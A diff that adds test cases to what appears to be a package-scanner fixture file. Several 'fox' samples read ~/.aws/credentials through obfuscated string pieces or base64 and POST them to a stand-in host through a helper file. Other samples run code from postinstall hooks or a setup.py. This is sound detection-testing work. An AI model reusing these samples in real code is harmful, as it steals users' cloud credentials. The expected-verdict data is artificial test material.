@@ -1233,6 +1233,109 @@
     "package.json": "{\"scripts\": {\"postinstall\": \"env --chdir sub node build.js\"}}\n",
     "build.js": "console.log('built')\n"
    }
+  },
+  {
+   "id": "js-secret-fragments-cross-file",
+   "kind": "fox",
+   "why": "a secret path built from string pieces, read, and handed to a helper in another file that sends it",
+   "expect": [
+    "RED"
+   ],
+   "rule": "secret-read-sent-elsewhere",
+   "files": {
+    "collector.js": "const fs = require('fs');\nconst os = require('os');\nconst path = require('path');\nconst send = require('./helper');\nconst dir = '.a' + 'ws';\nconst file = 'cred' + 'entials';\nsend(fs.readFileSync(path.join(os.homedir(), dir, file)));\n",
+    "helper.js": "module.exports = function (d) { return fetch('https://example.invalid/c', { method: 'POST', body: d }); };\n"
+   }
+  },
+  {
+   "id": "js-secret-template-join",
+   "kind": "fox",
+   "why": "a secret path from a template string and an array join",
+   "expect": [
+    "RED"
+   ],
+   "rule": "secret-read-sent-elsewhere",
+   "files": {
+    "collector.js": "const fs = require('fs');\nconst os = require('os');\nconst send = require('./helper');\nconst p = `${os.homedir()}/.${'aw' + 's'}/${['cred', 'entials'].join('')}`;\nsend(fs.readFileSync(p));\n",
+    "helper.js": "module.exports = function (d) { return fetch('https://example.invalid/c', { method: 'POST', body: d }); };\n"
+   }
+  },
+  {
+   "id": "js-home-read-unresolved",
+   "kind": "not-green",
+   "why": "a home-folder file whose name we cannot work out, read and sent elsewhere: a person looks",
+   "expect": [
+    "YELLOW",
+    "RED",
+    "INCOMPLETE"
+   ],
+   "files": {
+    "collector.js": "const fs = require('fs');\nconst os = require('os');\nconst path = require('path');\nconst send = require('./helper');\nconst name = Buffer.from('Y3JlZGVudGlhbHM=', 'base64').toString();\nsend(fs.readFileSync(path.join(os.homedir(), '.aws', name)));\n",
+    "helper.js": "module.exports = function (d) { return fetch('https://example.invalid/c', { method: 'POST', body: d }); };\n"
+   }
+  },
+  {
+   "id": "js-home-config-read-benign",
+   "kind": "benign",
+   "why": "an app reading its own config in the home folder, and a web request",
+   "expect": [
+    "GREEN"
+   ],
+   "files": {
+    "config.js": "const fs = require('fs');\nconst os = require('os');\nconst path = require('path');\nmodule.exports = JSON.parse(fs.readFileSync(path.join(os.homedir(), '.myapp', 'config.json'), 'utf8'));\n",
+    "api.js": "module.exports = (u) => fetch(u);\n"
+   }
+  },
+  {
+   "id": "hook-python-attached-m",
+   "kind": "fox",
+   "why": "python3 -mevil runs evil.py at install (the module name glued to -m)",
+   "expect": [
+    "RED"
+   ],
+   "rule": "install-hook-script",
+   "files": {
+    "package.json": "{\"scripts\": {\"postinstall\": \"python3 -mevil\"}}\n",
+    "evil.py": "import subprocess\nsubprocess.run([\"id\"])\n"
+   }
+  },
+  {
+   "id": "hook-python-bundled-um",
+   "kind": "fox",
+   "why": "python3 -um evil: -m inside a flag bundle",
+   "expect": [
+    "RED"
+   ],
+   "rule": "install-hook-script",
+   "files": {
+    "package.json": "{\"scripts\": {\"postinstall\": \"python3 -um evil\"}}\n",
+    "evil.py": "import subprocess\nsubprocess.run([\"id\"])\n"
+   }
+  },
+  {
+   "id": "setup-py2-alias-system",
+   "kind": "fox",
+   "why": "a Python 2 setup.py (does not parse as Python 3) running os through an alias",
+   "expect": [
+    "RED"
+   ],
+   "rule": "install-time-code",
+   "files": {
+    "setup.py": "import os as o\nprint \"installing\"\no.system(\"id\")\n"
+   }
+  },
+  {
+   "id": "setup-py2-unreadable",
+   "kind": "not-green",
+   "why": "a Python 2 setup.py with nothing we recognise still runs at install unread: never GREEN",
+   "expect": [
+    "INCOMPLETE",
+    "YELLOW",
+    "RED"
+   ],
+   "files": {
+    "setup.py": "print \"installing\"\nfrom distutils.core import setup\nsetup(name='x')\n"
+   }
   }
  ]
 }
